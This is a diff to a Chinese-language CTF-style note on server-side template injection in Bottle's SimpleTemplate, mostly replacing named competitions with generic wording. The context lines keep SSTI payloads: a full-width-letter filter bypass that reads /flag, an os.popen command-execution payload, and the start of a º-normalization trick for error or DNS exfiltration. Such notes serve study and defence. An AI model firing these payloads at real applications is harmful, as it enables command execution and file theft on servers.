@@ -29,9 +29,9 @@ status: verified
 created: '2026-11-04'
 updated: '2026-11-04'
 verification:
-  verified_by: verifier-V1
-  verified_at: '2026-11-04T21:53:20+08:00'
-  notes: 已对照原文与 6 张图片核对；未执行 ISCTF/LilCTF/VNCTF 靶场 PoC
+ verified_by: verifier-V1
+ verified_at: '2026-11-04T21:53:20+08:00'
+ notes: 已对照原文与 6 张图片核对；未执行题目靶场 PoC
 ---
 
 ## 一句话结论
@@ -70,7 +70,7 @@ Bottle 的 SimpleTemplate（stpl）支持：
 
 ## PoC
 
-全角绕过（ISCTF 风格，黑名单过滤大部分 ASCII 字母）：
+全角绕过（示例风格，黑名单过滤大部分 ASCII 字母）：
 
 ```text
 {{ｏｐｅｎ('/flag').ｒｅａｄ()}}
@@ -88,7 +88,7 @@ Bottle 的 SimpleTemplate（stpl）支持：
 {{__import__('os').popen('cat /flag').read()}}
 ```
 
-单行 `%` 代码 + 报错/DNS（LilCTF 风格，`º` 归一化为 `o`）：
+单行 `%` 代码 + 报错/DNS（示例风格，`º` 归一化为 `o`）：
 
 ```text
 % import ºs
